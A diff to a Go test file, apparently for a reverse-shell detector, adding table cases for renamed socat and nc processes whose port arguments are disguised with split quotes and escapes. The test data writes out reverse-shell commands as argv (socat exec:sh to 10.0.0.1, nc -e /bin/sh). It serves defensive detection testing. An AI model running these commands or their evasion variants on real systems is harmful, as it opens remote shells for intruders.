@@ -570,6 +570,11 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat with an escaped newline plus port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:\n +4455`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with a quoted escaped tab spaced port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:"\t 4455"`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with a split-quoted plus port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:" ""+4455`, "exec:sh")}, wantCount: 1},
+		// A quote pair split by another pair leaves the joined command line
+		// cut mid-pair: the scope still reads the address word whole.
+		{name: "renamed socat with a split-quoted space and plus port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1: " ""+"4455`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an escaped split-quoted space and plus port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:\ " ""+"4455`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat listener with a split-quoted space and plus port", processes: []Process{argvProcess("x", "/tmp/x", `tcp-listen: " ""+"4455`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat listener with a carriage-return port", processes: []Process{argvProcess("x", "/tmp/x", "tcp-listen:\r4455", "exec:sh")}, wantCount: 1},
 		{name: "renamed socat listener with a vertical-tab port", processes: []Process{argvProcess("x", "/tmp/x", "tcp-listen:\v4455", "exec:sh")}, wantCount: 1},
 		{name: "renamed socat listener with an escaped tab spaced port", processes: []Process{argvProcess("x", "/tmp/x", `tcp-listen:\t 4455`, "exec:sh")}, wantCount: 1},
@@ -590,7 +595,7 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat listener with an empty argv[0]", processes: []Process{argvProcess("x", "", "tcp-listen:4444,reuseaddr", "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with an empty argv[0] and the EXEC: address first", processes: []Process{argvProcess("x", "", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
 		{name: "nc -e with an empty argv[0]", processes: []Process{argvProcess("nc", "", "-e", "/bin/sh", "10.0.0.1", "4444")}, wantCount: 1},
-		{name: "nc -e with an empty argv[0] and no kernel name", processes: []Process{argvProcess("x", "", "nc", "-e", "/bin/sh", "10.0.0.1", "4444")}, wantCount: 1},
+		{name: "nc as the first argument after an empty argv[0]", processes: []Process{argvProcess("x", "", "nc", "-e", "/bin/sh", "10.0.0.1", "4444")}, wantCount: 1},
 		{name: "a shell -c with an empty argv[0]", processes: []Process{argvProcess("sh", "", "-c", "nc -e /bin/sh 10.0.0.1 4444")}, wantCount: 1},
 		{name: "a python one-liner with an empty argv[0]", processes: []Process{argvProcess("python3", "", "-c", "import socket;s=socket.socket()")}, wantCount: 1},
 		{name: "an interactive shell with an empty argv[0]", processes: []Process{argvProcess("bash", "", "-i")}, wantCount: 1},
